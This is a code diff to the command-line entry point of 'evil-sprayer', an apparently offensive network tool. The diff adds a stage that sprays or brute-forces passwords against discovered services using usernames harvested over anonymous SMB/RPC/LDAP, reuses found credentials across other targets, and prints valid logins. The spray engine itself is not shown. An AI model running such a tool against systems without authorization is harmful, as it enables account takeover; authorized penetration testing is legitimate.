@@ -1,15 +1,19 @@
 """evil-sprayer command-line entry point.
 
-Stages wired: 1) escalating nmap scan, 2) dynamic NSE discovery + searchsploit.
-Later stages (service-ID, username harvesting, credential attack, report) plug
-in here as they land.
+Stages wired: 1) escalating nmap scan, 2) dynamic NSE discovery + searchsploit,
+3) banner service-ID, 4) username harvesting, 5) quick wins, 6) credential
+spray/brute engine. Later stages (lockout-policy-aware spraying, hashcat rules,
+resume/loot, report) plug in here as they land.
 """
 from __future__ import annotations
 
 import argparse
+import os
 import sys
 
 from . import __version__
+from .attack.checkers import CHECKERS
+from .attack.engine import Policy, SprayEngine, Target
 from .enrich import searchsploit
 from .enrich.nse import discover_for_host, execute, load_script_db
 from .harvest.users import harvest
@@ -52,6 +56,20 @@ def build_parser() -> argparse.ArgumentParser:
                    help="AD domain (helps LDAP harvesting build the base DN).")
     p.add_argument("--no-quickwins", action="store_true",
                    help="Skip anonymous-access and default-credential checks.")
+
+    g = p.add_argument_group("credential attack (Stage 6)")
+    g.add_argument("-u", "--users", default=None,
+                   help="Username, comma-list, or file. Defaults to harvested users.")
+    g.add_argument("-P", "--passwords", default=None,
+                   help="Password, comma-list, or file. Required to spray.")
+    g.add_argument("--brute", action="store_true",
+                   help="User-outer brute mode (default is lockout-safe spray).")
+    g.add_argument("--delay", type=float, default=0.0,
+                   help="Seconds between attempts (anti-lockout throttle).")
+    g.add_argument("--max-tries", type=int, default=None,
+                   help="Max attempts per username (lockout guard).")
+    g.add_argument("--no-reuse", action="store_true",
+                   help="Do not spray found creds across other targets.")
     return p
 
 
@@ -120,22 +138,84 @@ def _quickwins(h: HostResult) -> None:
             print(f"    -> [{f.port}/{f.service}] {f.detail}")
 
 
-def _harvest(h: HostResult, args) -> None:
+def _harvest(h: HostResult, args) -> list[str]:
     open_nums = {p.port for p in h.open_ports}
     has_smb = bool(open_nums & _SMB_PORTS)
     has_ldap = bool(open_nums & _LDAP_PORTS)
     if not (has_smb or has_ldap):
-        return
+        return []
     print("\n  Harvesting usernames (anonymous SMB/RPC/LDAP)...")
     res = harvest(h.address, domain=args.domain,
                   try_rid=has_smb, try_rpc=has_smb, try_ldap=has_ldap)
     if not res.users:
         print("    no usernames recovered (null/anon access likely denied)")
-        return
+        return []
     dom = f" [domain: {res.domain}]" if res.domain else ""
     print(f"    {len(res.users)} user(s) via {', '.join(res.sources)}{dom}:")
     print("      " + ", ".join(res.users[:30])
           + (f" ... (+{len(res.users) - 30})" if len(res.users) > 30 else ""))
+    return res.users
+
+
+def _load_list(value: str | None) -> list[str]:
+    """Interpret a CLI value as a file of lines, else a comma-separated list."""
+    if not value:
+        return []
+    if os.path.isfile(value):
+        with open(value, encoding="utf-8", errors="replace") as fh:
+            return [ln.rstrip("\n") for ln in fh if ln.strip()]
+    return [v for v in value.split(",") if v]
+
+
+def _targets_for(hosts: list[HostResult]) -> list[Target]:
+    targets: list[Target] = []
+    for h in hosts:
+        for port in h.open_ports:
+            svc = port.service.name.lower()
+            if svc in CHECKERS:
+                targets.append(Target(h.address, port.port, svc))
+    return targets
+
+
+def _attack(hosts: list[HostResult], users: list[str], args) -> None:
+    passwords = _load_list(args.passwords)
+    if not passwords:
+        print("\n[*] No --passwords given; skipping credential attack. "
+              "(Recon/quick-wins only.)", file=sys.stderr)
+        return
+    if not users:
+        print("\n[!] No usernames (none given and none harvested); cannot spray.",
+              file=sys.stderr)
+        return
+    targets = _targets_for(hosts)
+    if not targets:
+        print("\n[!] No sprayable services found.", file=sys.stderr)
+        return
+
+    policy = Policy(delay=args.delay, max_tries_per_user=args.max_tries)
+    engine = SprayEngine(policy=policy)
+    mode = "brute" if args.brute else "spray"
+    svc_list = ", ".join(sorted({t.service for t in targets}))
+    print(f"\n[*] Credential {mode}: {len(users)} user(s) x {len(passwords)} "
+          f"password(s) against {len(targets)} target(s) [{svc_list}]")
+    if args.delay or args.max_tries:
+        print(f"    anti-lockout: delay={args.delay}s "
+              f"max-tries/user={args.max_tries}", file=sys.stderr)
+
+    engine.spray(targets, users, passwords, mode=mode)
+    if not args.no_reuse and engine.found:
+        engine.reuse(targets)
+
+    if engine.found:
+        print(f"\n[+] VALID CREDENTIALS ({len(engine.found)}):")
+        for r in engine.found:
+            print(f"    {r.host}:{r.port}/{r.service}  {r.username}:{r.password or '<blank>'}")
+    else:
+        print("\n[-] No valid credentials found.")
+    s = engine.stats
+    print(f"    attempts={s.attempts} valid={s.valid} "
+          f"skipped(dedup={s.skipped_dedup}, solved={s.skipped_solved}, "
+          f"lockout={s.skipped_lockout})", file=sys.stderr)
 
 
 def cmd_scan(target: str, args) -> int:
@@ -150,9 +230,13 @@ def cmd_scan(target: str, args) -> int:
         return 2
 
     db = load_script_db()
+    identified: list[HostResult] = []
+    harvested: list[str] = []
+    seen_users: set[str] = set()
     for h in hosts:
         if not args.no_banner and h.open_ports:
             h = identify_host(h)
+        identified.append(h)
         state = "up" if h.up else "down"
         name = f" ({h.hostname})" if h.hostname else ""
         print(f"\n{h.address}{name} — {state}  [scan stage: {h.scan_stage}]")
@@ -165,7 +249,14 @@ def cmd_scan(target: str, args) -> int:
         if not args.no_quickwins:
             _quickwins(h)
         if not args.no_harvest:
-            _harvest(h, args)
+            for u in _harvest(h, args):
+                if u.lower() not in seen_users:
+                    seen_users.add(u.lower())
+                    harvested.append(u)
+
+    # Stage 6: credential attack across all discovered targets.
+    users = _load_list(args.users) or harvested
+    _attack(identified, users, args)
     return 0
 
 
